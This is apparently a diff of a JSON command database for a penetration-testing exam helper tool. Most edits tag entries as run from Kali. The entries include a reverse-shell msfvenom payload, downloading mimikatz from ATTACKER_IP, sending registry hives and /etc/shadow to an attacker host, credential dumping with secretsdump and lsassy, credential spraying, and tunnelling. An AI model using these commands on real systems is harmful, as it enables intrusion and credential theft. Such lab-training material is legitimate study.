-    "explanation": "On Kali, extract the local NTLM hashes from the saved hives"
+    "explanation": "On Kali, extract the local NTLM hashes from the saved hives",
+    "env": "kali"
    }
   ],
   "links": [
@@ -16526,7 +16693,8 @@
    },
    {
     "cmd": "peasread wp.txt",
-    "explanation": "[KALI] peasread 2.0 on the capture: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services, DLL hijack folders, PowerShell history and stored credentials first, each with the next command. It reads PowerShell and cmd captures that the PEASS-ng parsers crash on"
+    "explanation": "Peasread 2.0 on the capture: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services, DLL hijack folders, PowerShell history and stored credentials first, each with the next command. It reads PowerShell and cmd captures that the PEASS-ng parsers crash on",
+    "env": "kali"
    },
    {
     "cmd": "C:\\Windows\\Temp\\wp.exe fast > C:\\Windows\\Temp\\wp.txt",
@@ -16576,7 +16744,8 @@
   "commands": [
    {
     "cmd": "peasread wp.txt",
-    "explanation": "[KALI] After evil-winrm download C:\\Windows\\Temp\\wp.txt wp.txt: CHECK THESE FIRST ranks the Windows leads with the card each one belongs to. The findstr lines below are the on-target fallback"
+    "explanation": "After evil-winrm download C:\\Windows\\Temp\\wp.txt wp.txt: CHECK THESE FIRST ranks the Windows leads with the card each one belongs to. The findstr lines below are the on-target fallback",
+    "env": "kali"
    },
    {
     "cmd": "findstr /i /c:\"SeImpersonate\" /c:\"SeAssignPrimary\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"SeDebug\" /c:\"SeLoadDriver\" C:\\Windows\\Temp\\wp.txt",
@@ -16594,7 +16763,8 @@
   "alternatives": [
    {
     "cmd": "peasread wp.txt --top 50 && xdg-open wp.html",
-    "explanation": "[KALI] With the fifty strongest red lines and the offline HTML report"
+    "explanation": "With the fifty strongest red lines and the offline HTML report",
+    "env": "kali"
    },
    {
     "cmd": "findstr /i /c:\"127.0.0.1\" /c:\"0.0.0.0\" /c:\"Scheduled\" /c:\"Installed\" C:\\Windows\\Temp\\wp.txt",
@@ -17058,7 +17228,8 @@
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o Vuln.exe",
     "explanation": "Build the reverse-shell payload on Kali, named to match the path break (e.g. Vuln.exe)",
-    "note": "Metasploit/msfvenom payload; expect to need AV evasion on a defended host."
+    "note": "Metasploit/msfvenom payload; expect to need AV evasion on a defended host.",
+    "env": "kali"
    },
    {
     "cmd": "copy Vuln.exe \"C:\\Program Files\\Vuln.exe\" && sc stop <ServiceName> && sc start <ServiceName>",
@@ -17567,7 +17738,8 @@
     "cmd": "impacket-psexec '<USER>':'<PASS>'@$IP",
     "explanation": "SYSTEM shell from the credential. It is a cmd shell - set \"My shell is\" to cmd",
     "section": "SHELL",
-    "route": "Creds only (from Kali)"
+    "route": "Creds only (from Kali)",
+    "env": "kali"
    },
    {
     "cmd": "impacket-wmiexec '<USER>':'<PASS>'@$IP",
@@ -17575,7 +17747,8 @@
     "section": "SHELL",
     "route": "Creds only (from Kali)",
     "fallback": true,
-    "useWhen": "psexec is caught by AV or ADMIN$ is not writable"
+    "useWhen": "psexec is caught by AV or ADMIN$ is not writable",
+    "env": "kali"
    }
   ],
   "links": [
@@ -17645,7 +17818,8 @@
     "explanation": "WinRM instead of SMB - a PowerShell shell, so set \"My shell is\" to PowerShell",
     "section": "SHELL",
     "route": "Creds only (from Kali)",
-    "fallback": true
+    "fallback": true,
+    "env": "kali"
    },
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
@@ -17679,7 +17853,8 @@
     "cmd": "impacket-secretsdump '<USER>':'<PASS>'@$IP",
     "explanation": "SAM and LSA secrets in one remote pass - nothing on disk for AV",
     "section": "DUMP",
-    "route": "Creds only (from Kali)"
+    "route": "Creds only (from Kali)",
+    "env": "kali"
    },
    {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' --local-auth -M lsassy",
@@ -17687,7 +17862,8 @@
     "section": "DUMP",
     "route": "Creds only (from Kali)",
     "fallback": true,
-    "useWhen": "you also want the LSASS logons without touching the box"
+    "useWhen": "you also want the LSASS logons without touching the box",
+    "env": "kali"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
@@ -17729,11 +17905,12 @@
    },
    {
     "cmd": "impacket-smbserver s . -smb2support -username k -password k",
-    "explanation": "Kali, in an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
+    "explanation": "In an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd",
-    "fallback": true
+    "fallback": true,
+    "env": "kali"
    },
    {
     "cmd": "net use \\\\ATTACKER_IP\\s /user:k k & copy C:\\Windows\\Temp\\sam \\\\ATTACKER_IP\\s\\ & copy C:\\Windows\\Temp\\sys \\\\ATTACKER_IP\\s\\ & copy C:\\Windows\\Temp\\sec \\\\ATTACKER_IP\\s\\ ",
@@ -17753,10 +17930,11 @@
    },
    {
     "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "explanation": "Kali: parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords",
+    "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords",
     "section": "DUMP",
     "route": "A shell on the box",
-    "fallback": true
+    "fallback": true,
+    "env": "kali"
    },
    {
     "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config 2>nul | findstr /v AppData & dir C:\\windows.old\\Windows\\System32\\config\\ 2>nul",
@@ -17790,7 +17968,8 @@
    {
     "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
     "explanation": "Every hash across the other assigned boxes as a local account before you start the next one from scratch. File each hit in Loot",
-    "section": "SPRAY"
+    "section": "SPRAY",
+    "env": "kali"
    }
   ],
   "seeAlso": [
@@ -17840,7 +18019,8 @@
    },
    {
     "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
-    "explanation": "Extract local account hashes offline on Kali"
+    "explanation": "Extract local account hashes offline on Kali",
+    "env": "kali"
    }
   ],
   "links": [
@@ -17927,13 +18107,18 @@
   "description": "local.txt is the low-priv proof, proof.txt the admin/root proof. Capture each with the flag, whoami, hostname and the IP in ONE screenshot - no screenshot, no points. Tick the box in the Workbook (User / Root) the moment you have it; the score bar counts those.",
   "commands": [
    {
-    "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
+    "cmd": "cmd /c \"dir /s /b C:\\Users\\local.txt C:\\Users\\proof.txt 2>nul\"",
+    "explanation": "Find the flag first - it is not always on your own Desktop. Searches every profile you can read; runs from cmd and from evil-winrm. Then type the path it prints",
+    "section": "LOCAL.TXT (user)"
+   },
+   {
+    "cmd": "type \"<PATH>\" & whoami & hostname & ipconfig | findstr IPv4",
     "shell": "cmd",
     "section": "LOCAL.TXT (user)",
     "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
    },
    {
-    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "cmd": "type \"<PATH>\"; whoami; hostname; ipconfig | findstr IPv4",
     "shell": "ps",
     "section": "LOCAL.TXT (user)",
     "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
@@ -17941,12 +18126,6 @@
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
     "shell": "cmd",
-    "section": "PROOF.TXT (admin)",
-    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "shell": "ps",
     "section": "PROOF.TXT (admin)",
     "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
    }
@@ -18009,6 +18188,12 @@
   ],
   "alternatives": [
    {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "shell": "ps",
+    "section": "PROOF.TXT (admin)",
+    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
+   },
+   {
     "cmd": "dir /s /b C:\\local.txt C:\\proof.txt 2>nul",
     "shell": "cmd",
     "section": "PROOF.TXT (admin)",
@@ -18027,7 +18212,8 @@
    {
     "cmd": "markreport proof -m $HOSTNAME -k proof.txt -v '<FLAG>' && markreport shot -m $HOSTNAME -t proof",
     "section": "RECORD",
-    "explanation": "[KALI] Record the flag in the report tool and tag the screenshot"
+    "explanation": "Record the flag in the report tool and tag the screenshot",
+    "env": "kali"
    }
   ],
   "seeAlso": [
@@ -18067,7 +18253,8 @@
     "cmd": "ssh '<USER>'@$IP",
     "explanation": "Log in with the password. If it is root's you are done with this section; if not, sudo -i next",
     "section": "SHELL",
-    "route": "SSH creds / key (from Kali)"
+    "route": "SSH creds / key (from Kali)",
+    "env": "kali"
    },
    {
     "cmd": "chmod 600 id_rsa && ssh -i id_rsa '<USER>'@$IP",
@@ -18208,10 +18395,11 @@
    },
    {
     "cmd": "nc -lvnp 4444 > shadow",
-    "explanation": "Kali: catch the file instead of copying it from the terminal",
+    "explanation": "Catch the file instead of copying it from the terminal",
     "section": "DUMP",
     "fallback": true,
-    "useWhen": "the shadow file is too long to copy cleanly"
+    "useWhen": "the shadow file is too long to copy cleanly",
+    "env": "kali"
    },
    {
     "cmd": "cat /etc/shadow > /dev/tcp/ATTACKER_IP/4444",
@@ -18221,8 +18409,9 @@
    },
    {
     "cmd": "john shadow --wordlist=/usr/share/wordlists/rockyou.txt",
-    "explanation": "Kali: crack the copied shadow while the rest of this runs - john reads the shadow format directly. A cracked password is reused on the next box more often than not",
-    "section": "DUMP"
+    "explanation": "Crack the copied shadow while the rest of this runs - john reads the shadow format directly. A cracked password is reused on the next box more often than not",
+    "section": "DUMP",
+    "env": "kali"
    },
    {
     "cmd": "find / -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_ecdsa' 2>/dev/null",
@@ -18257,12 +18446,14 @@
    {
     "cmd": "nxc ssh $ALL_IPS -u '<USER>' -p '<PASS>' --continue-on-success",
     "explanation": "Move on: every password and every cracked hash across every other box before you start the next one from scratch. File each hit in Loot with the box it works on",
-    "section": "SPRAY"
+    "section": "SPRAY",
+    "env": "kali"
    },
    {
     "cmd": "ssh -i id_rsa '<USER>'@'<NEXT_IP>'",
     "explanation": "And every key you found against every other host, as every user who had it - set the next box's IP. Then clean up what you changed on this box",
-    "section": "SPRAY"
+    "section": "SPRAY",
+    "env": "kali"
    }
   ],
   "workflow": true,
@@ -19096,7 +19287,8 @@
     "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "explanation": "SYSTEM shell from the credential. It is a cmd shell - set \"My shell is\" to cmd",
     "section": "SHELL",
-    "route": "Creds only (from Kali)"
+    "route": "Creds only (from Kali)",
+    "env": "kali"
    },
    {
     "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
@@ -19104,7 +19296,8 @@
     "section": "SHELL",
     "route": "Creds only (from Kali)",
     "fallback": true,
-    "useWhen": "psexec is caught by AV or ADMIN$ is not writable"
+    "useWhen": "psexec is caught by AV or ADMIN$ is not writable",
+    "env": "kali"
    }
   ],
   "links": [
@@ -19186,7 +19379,8 @@
     "explanation": "WinRM instead of SMB - a PowerShell shell, so set \"My shell is\" to PowerShell",
     "section": "SHELL",
     "route": "Creds only (from Kali)",
-    "fallback": true
+    "fallback": true,
+    "env": "kali"
    },
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
@@ -19220,7 +19414,8 @@
     "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "explanation": "SAM, LSA secrets and the cached domain logons in one remote pass - nothing on disk for AV. _SC_ entries are service-account passwords in cleartext",
     "section": "DUMP",
-    "route": "Creds only (from Kali)"
+    "route": "Creds only (from Kali)",
+    "env": "kali"
    },
    {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -M lsassy",
@@ -19228,7 +19423,8 @@
     "section": "DUMP",
     "route": "Creds only (from Kali)",
     "fallback": true,
-    "useWhen": "you also want the LSASS logons without touching the box"
+    "useWhen": "you also want the LSASS logons without touching the box",
+    "env": "kali"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
@@ -19270,11 +19466,12 @@
    },
    {
     "cmd": "impacket-smbserver s . -smb2support -username k -password k",
-    "explanation": "Kali, in an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
+    "explanation": "In an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd",
-    "fallback": true
+    "fallback": true,
+    "env": "kali"
    },
    {
     "cmd": "net use \\\\ATTACKER_IP\\s /user:k k & copy C:\\Windows\\Temp\\sam \\\\ATTACKER_IP\\s\\ & copy C:\\Windows\\Temp\\sys \\\\ATTACKER_IP\\s\\ & copy C:\\Windows\\Temp\\sec \\\\ATTACKER_IP\\s\\ ",
@@ -19294,10 +19491,11 @@
    },
    {
     "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "explanation": "Kali: parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords",
+    "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords",
     "section": "DUMP",
     "route": "A shell on the box",
-    "fallback": true
+    "fallback": true,
+    "env": "kali"
    },
    {
     "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config 2>nul | findstr /v AppData & dir C:\\windows.old\\Windows\\System32\\config\\ 2>nul",
@@ -19326,19 +19524,22 @@
    {
     "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
     "explanation": "Every LOCAL hash across the assigned IPs as a local account - the same local Administrator is often on the next box. File each hit in Loot with the box it works on",
-    "section": "SPRAY"
+    "section": "SPRAY",
+    "env": "kali"
    },
    {
     "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
     "explanation": "Every DOMAIN credential across the set, the DC included. Pwn3d! on the DC is the takeover - the tell turns green when you file it",
-    "section": "SPRAY"
+    "section": "SPRAY",
+    "env": "kali"
    },
    {
     "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
     "explanation": "Re-collect as the new principal, mark it Owned, run Shortest Path from Owned Principals",
     "section": "SPRAY",
     "fallback": true,
-    "useWhen": "nothing new reached the DC"
+    "useWhen": "nothing new reached the DC",
+    "env": "kali"
    }
   ],
   "seeAlso": [
@@ -19493,11 +19694,13 @@
   "commands": [
    {
     "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --lsa",
-    "explanation": "Remote LSA secrets dump over SMB: service account passwords, autologon credentials and cached domain logons, without dropping anything on the host"
+    "explanation": "Remote LSA secrets dump over SMB: service account passwords, autologon credentials and cached domain logons, without dropping anything on the host",
+    "env": "kali"
    },
    {
     "cmd": "impacket-secretsdump domain.local/user:password@$IP",
-    "explanation": "The fuller remote dump — local SAM, LSA secrets and cached domain credentials in one go. The usual first move once you have admin on a host"
+    "explanation": "The fuller remote dump — local SAM, LSA secrets and cached domain credentials in one go. The usual first move once you have admin on a host",
+    "env": "kali"
    }
   ],
   "links": [
@@ -19667,13 +19870,18 @@
   "description": "local.txt is the low-priv proof, proof.txt the admin/root proof. Capture each with the flag, whoami, hostname and the IP in ONE screenshot - no screenshot, no points. Tick the box in the Workbook (User / Root) the moment you have it; the score bar counts those.",
   "commands": [
    {
-    "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
+    "cmd": "cmd /c \"dir /s /b C:\\Users\\local.txt C:\\Users\\proof.txt 2>nul\"",
+    "explanation": "Find the flag first - it is not always on your own Desktop. Searches every profile you can read; runs from cmd and from evil-winrm. Then type the path it prints",
+    "section": "WINDOWS"
+   },
+   {
+    "cmd": "type \"<PATH>\" & whoami & hostname & ipconfig | findstr IPv4",
     "shell": "cmd",
     "section": "WINDOWS",
     "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
    },
    {
-    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "cmd": "type \"<PATH>\"; whoami; hostname; ipconfig | findstr IPv4",
     "shell": "ps",
     "section": "WINDOWS",
     "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
@@ -19681,12 +19889,6 @@
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
     "shell": "cmd",
-    "section": "WINDOWS",
-    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "shell": "ps",
     "section": "WINDOWS",
     "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
    }
@@ -19749,6 +19951,12 @@
   ],
   "alternatives": [
    {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "shell": "ps",
+    "section": "WINDOWS",
+    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
+   },
+   {
     "cmd": "dir /s /b C:\\local.txt C:\\proof.txt 2>nul",
     "shell": "cmd",
     "section": "WINDOWS",
@@ -19784,7 +19992,8 @@
    {
     "cmd": "markreport proof -m $HOSTNAME -k proof.txt -v '<FLAG>' && markreport shot -m $HOSTNAME -t proof",
     "section": "RECORD",
-    "explanation": "[KALI] Record the flag in the report tool and tag the screenshot"
+    "explanation": "Record the flag in the report tool and tag the screenshot",
+    "env": "kali"
    }
   ],
   "seeAlso": [
@@ -20725,7 +20934,8 @@
   "commands": [
    {
     "cmd": "sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
-    "explanation": "[KALI] Start the proxy and wait for the agent to call back on 11601"
+    "explanation": "Start the proxy and wait for the agent to call back on 11601",
+    "env": "kali"
    },
    {
     "cmd": "C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
@@ -20820,7 +21030,8 @@
   "commands": [
    {
     "cmd": "chisel server -p 8000 --reverse",
-    "explanation": "Chisel server on Kali in reverse mode, so the target connects out to you rather than the other way round"
+    "explanation": "Chisel server on Kali in reverse mode, so the target connects out to you rather than the other way round",
+    "env": "kali"
    },
    {
     "cmd": "./chisel client ATTACKER_IP:8000 R:socks",
@@ -20913,17 +21124,20 @@
    },
    {
     "cmd": "ssh -o ProxyCommand='ncat --proxy-type socks5 --proxy 127.0.0.1:1080 %h %p' '<USER>'@'<INTERNAL_IP>'",
-    "explanation": "SSH through a SOCKS proxy without proxychains - useful when proxychains mangles the session"
+    "explanation": "SSH through a SOCKS proxy without proxychains - useful when proxychains mangles the session",
+    "env": "kali"
    },
    {
     "cmd": "ssh -D 9050 user@$IP",
     "explanation": "Dynamic SOCKS proxy over SSH - the zero-install version when you already have SSH credentials on the pivot",
-    "note": "Listens on 127.0.0.1:9050, which happens to match the proxychains default."
+    "note": "Listens on 127.0.0.1:9050, which happens to match the proxychains default.",
+    "env": "kali"
    },
    {
     "cmd": "ssh -L 445:172.16.0.10:445 user@$IP",
     "explanation": "Forward a single internal service to a local port, no proxychains needed",
-    "note": "The cleanest option when you want exactly one service on one internal host."
+    "note": "The cleanest option when you want exactly one service on one internal host.",
+    "env": "kali"
    },
    {
     "cmd": "sshuttle -r user@$IP $SUBNET",
